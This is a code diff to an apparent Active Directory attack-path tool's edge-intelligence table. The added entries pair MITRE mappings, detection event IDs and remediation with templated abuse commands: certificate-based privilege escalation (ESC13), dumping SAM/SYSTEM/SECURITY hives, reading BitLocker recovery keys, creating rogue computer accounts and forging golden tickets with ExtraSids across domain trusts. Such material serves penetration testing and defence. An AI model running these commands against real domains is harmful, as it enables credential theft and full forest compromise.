@@ -550,6 +550,24 @@ export const EDGE_INTEL = {
     references: ["SpecterOps Certified Pre-Owned: ESC8", "MITRE ATT&CK T1649"]
   },
 
+  ESC13: {
+    category: "ADCS",
+    mitre: "T1649 (Issuance Policy Linked to Privileged Group - ESC13)",
+    summary: "Certificate template defines a Client Authentication EKU with an Issuance Policy OID linked via msDS-OIDToGroupLink to a security group. Authenticating with the issued certificate grants that group's privileges in the Kerberos TGT.",
+    linuxAbuse: ({ srcName, tgtName, dom, dc }) => {
+      const tpl = stripDomain(srcName);
+      return `# Step 1: Request certificate (check template MinKeySize if 4096 is required)\n` +
+        `certipy req -u 'user@${dom}' -p '<pass>' -dc-ip ${dc} -ca <ca_name> -template '${tpl}'\n` +
+        `# Step 2: Obtain TGT carrying ${stripDomain(tgtName)} privileges\n` +
+        `certipy auth -pfx user.pfx -dc-ip ${dc}`;
+    },
+    windowsAbuse: ({ srcName }) =>
+      `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(srcName)}\nRubeus.exe asktgt /user:<user> /certificate:cert.pem /ptt`,
+    opsec: "Logs CA issuance Event IDs 4886/4887 and Kerberos PKINIT TGT Event ID 4768 with the linked group SID injected into the PAC.",
+    remediation: "Remove msDS-OIDToGroupLink from the issuance policy OID or restrict Certificate-Enrollment permissions on the template.",
+    references: ["SpecterOps Certified Pre-Owned: ESC13", "MITRE ATT&CK T1649"]
+  },
+
   Enroll: {
     category: "ADCS",
     mitre: "T1649 (Certificate Template Enrollment)",
@@ -567,10 +585,28 @@ export const EDGE_INTEL = {
     category: "Membership",
     mitre: "T1069 (Permission Group Membership)",
     summary: "Security group membership inheritance. All ACLs, privileges, and Tier-0 roles assigned to the target group apply to this principal.",
-    linuxAbuse: ({ srcSam, tgtName }) =>
-      `# Effective membership already present at logon:\n# ${srcSam} -> ${stripDomain(tgtName)} (no exploitation command required)`,
-    windowsAbuse: ({ tgtName }) =>
-      `Get-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Recurse`,
+    linuxAbuse: ({ srcSam, tgtName, dc }) => {
+      const grp = stripDomain(tgtName).toUpperCase();
+      if (grp === "BACKUP OPERATORS") {
+        return `# Abusing SeBackupPrivilege on DC to dump SAM/SYSTEM/SECURITY or NTDS:\n` +
+          `nxc smb ${dc} -u '${srcSam}' -p '<pass>' -M backup_operator`;
+      }
+      if (grp === "REMOTE MANAGEMENT USERS") {
+        return `# Connect over WinRM (TCP 5985):\n` +
+          `evil-winrm -i ${dc} -u '${srcSam}' -p '<pass>'`;
+      }
+      return `# Effective membership already present at logon:\n# ${srcSam} -> ${stripDomain(tgtName)} (no exploitation command required)`;
+    },
+    windowsAbuse: ({ tgtName }) => {
+      const grp = stripDomain(tgtName).toUpperCase();
+      if (grp === "BACKUP OPERATORS") {
+        return `reg save HKLM\\SAM C:\\Temp\\sam.hiv & reg save HKLM\\SYSTEM C:\\Temp\\sys.hiv & reg save HKLM\\SECURITY C:\\Temp\\sec.hiv`;
+      }
+      if (grp === "REMOTE MANAGEMENT USERS") {
+        return `Enter-PSSession -ComputerName <dc_hostname>`;
+      }
+      return `Get-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Recurse`;
+    },
     opsec: "Passive group inheritance evaluated during token generation at logon (no runtime modification noise).",
     remediation: "Apply least-privilege group scoping and remove non-Tier-0 users from nested privileged groups.",
     references: ["BloodHound CE Edge: MemberOf"]
@@ -598,6 +634,58 @@ export const EDGE_INTEL = {
     opsec: "Passive topology relationship.",
     remediation: "Ensure Tier-0 servers and admin accounts stay inside dedicated Tier-0 OUs.",
     references: ["BloodHound CE Edge: Contains"]
+  },
+
+  CreateChild: {
+    category: "Access Control",
+    mitre: "T1136.002 (Create Account: Domain Account)",
+    summary: "Permits creating new child objects (such as computer accounts) under the target OU, enabling RBCD, SPN, or UPN-based attacks.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add computer 'PWNPC' 'Password123!' --ou '${tgtName}'`,
+    windowsAbuse: ({ tgtName }) =>
+      `New-ADComputer -Name 'PWNPC' -Path '${tgtName}'`,
+    opsec: "Generates Event ID 4741 (computer account created) and Event ID 5137 (directory service object created).",
+    remediation: "Restrict CreateChild rights on organizational units strictly to Tier-0 administrators.",
+    references: ["MITRE ATT&CK T1136.002"]
+  },
+
+  ReadBitLockerRecovery: {
+    category: "Credential Access",
+    mitre: "T1552 (Unsecured Credentials)",
+    summary: "Grants read access to AD-stored BitLocker recovery passwords (msFVE-RecoveryInformation) for the target computer.",
+    linuxAbuse: ({ srcSam, dom, dc, tgtName }) =>
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' get search --filter '(objectClass=msFVE-RecoveryInformation)' --attr msFVE-RecoveryPassword # target ${stripDomain(tgtName)}`,
+    windowsAbuse: ({ tgtName }) =>
+      `Get-ADObject -Filter {objectClass -eq 'msFVE-RecoveryInformation'} -Properties msFVE-RecoveryPassword # host ${stripDomain(tgtName)}`,
+    opsec: "Generates LDAP search traffic (or Event ID 4662 if SACL auditing is configured on msFVE-RecoveryInformation).",
+    remediation: "Restrict ReadProperty on msFVE-RecoveryInformation objects and computer containers to Tier-0 administrators only.",
+    references: ["MITRE ATT&CK T1552"]
+  },
+
+  SameForestTrust: {
+    category: "Domain Trust",
+    mitre: "T1484.002 (Domain Trust Modification / ExtraSids)",
+    summary: "Intra-forest parent/child trust. Compromising a child domain allows forging Enterprise Admins (RID 519) ExtraSids into the forest root.",
+    linuxAbuse: ({ dom }) =>
+      `raiseChild.py '${dom}/Administrator:<pass>'`,
+    windowsAbuse: () =>
+      `kerberos::golden /user:Administrator /domain:<child> /sid:<child_sid> /krbtgt:<child_krbtgt> /sids:<root_sid>-519 /ptt`,
+    opsec: "Inter-realm TGT referral to the forest root DC (Event ID 4769 / unusual Enterprise Admins SID in child referral).",
+    remediation: "Treat every child domain controller in an AD forest as Tier-0 equivalent and isolate administrative tiers.",
+    references: ["MITRE ATT&CK T1484.002"]
+  },
+
+  CrossForestTrust: {
+    category: "Domain Trust",
+    mitre: "T1484.002 (Cross-Forest SID Filtering Bypass)",
+    summary: "External or forest trust without SID filtering (QUARANTINED_DOMAIN disabled or TREAT_AS_EXTERNAL), enabling ExtraSids injection with RID >= 1000.",
+    linuxAbuse: ({ dom }) =>
+      `ticketer.py -domain ${dom} -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>`,
+    windowsAbuse: () =>
+      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt`,
+    opsec: "Cross-forest TGS requests carrying injected RID >= 1000 SIDHistory values across the trust boundary.",
+    remediation: "Enable SID filtering (Set-ADTrust -SIDFilteringQuarantined Enabled) and disable TREAT_AS_EXTERNAL.",
+    references: ["MITRE ATT&CK T1484.002"]
   }
 };
 
